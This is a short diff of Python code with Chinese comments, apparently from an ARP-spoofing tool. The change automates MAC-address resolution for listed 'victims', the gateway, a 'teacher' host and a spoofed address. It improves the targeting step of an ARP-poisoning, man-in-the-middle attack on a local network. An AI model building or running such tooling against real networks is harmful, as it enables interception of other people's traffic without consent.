@@ -38,12 +38,13 @@ def _iface(name):
 
 
 def _victims(text, iface_name, need_mac=True):
-    """把 IP 列表补成 {ip, mac}；MAC 只从邻居表来，查不到就明说怎么办。"""
+    """把 IP 列表补成 {ip, mac}；查不到就主动解析一次（不再要求用户先 ping）。"""
     rows = []
     for ip in _split_list(text):
-        mac = ARP.mac_of(ip, iface_name)
+        mac = ARP.mac_of(ip, iface_name) or ARP.resolve_mac(ip, iface_name)
         if not mac and need_mac:
-            print("跳过 %s：邻居表里没有它的 MAC（先 `arp scan`，或先 ping 一次）" % ip)
+            print("跳过 %s：解析不到它的 MAC（目标可能关机/不同网段，或被交换机 ARP 抑制；"
+                  "确认后可加 --*-mac 手填）" % ip)
             continue
         rows.append({"ip": ip, "mac": mac})
     return rows
@@ -59,11 +60,15 @@ def _context(args, iface, victims):
         "my_ip": iface.get("ip", ""),
         "prefix": iface.get("prefix") or 24,
         "gateway_ip": gateway_ip,
-        "gateway_mac": args.gateway_mac or ARP.mac_of(gateway_ip, iface.get("name")),
+        # 手填优先；没填就主动解析（邻居表 → ARP 请求 → ping 兜底），不把这一步留给用户
+        "gateway_mac": args.gateway_mac
+        or ARP.resolve_mac(gateway_ip, iface.get("name")),
         "teacher_ip": teacher_ip,
-        "teacher_mac": args.teacher_mac or ARP.mac_of(teacher_ip, iface.get("name")),
+        "teacher_mac": args.teacher_mac
+        or ARP.resolve_mac(teacher_ip, iface.get("name")),
         "custom_ip": custom_ip,
-        "custom_mac": args.spoof_mac or ARP.mac_of(custom_ip, iface.get("name")),
+        "custom_mac": args.spoof_mac
+        or ARP.resolve_mac(custom_ip, iface.get("name")),
         "victims": victims,
         "forward_ok": ARP.forward_supported()[0],
     }
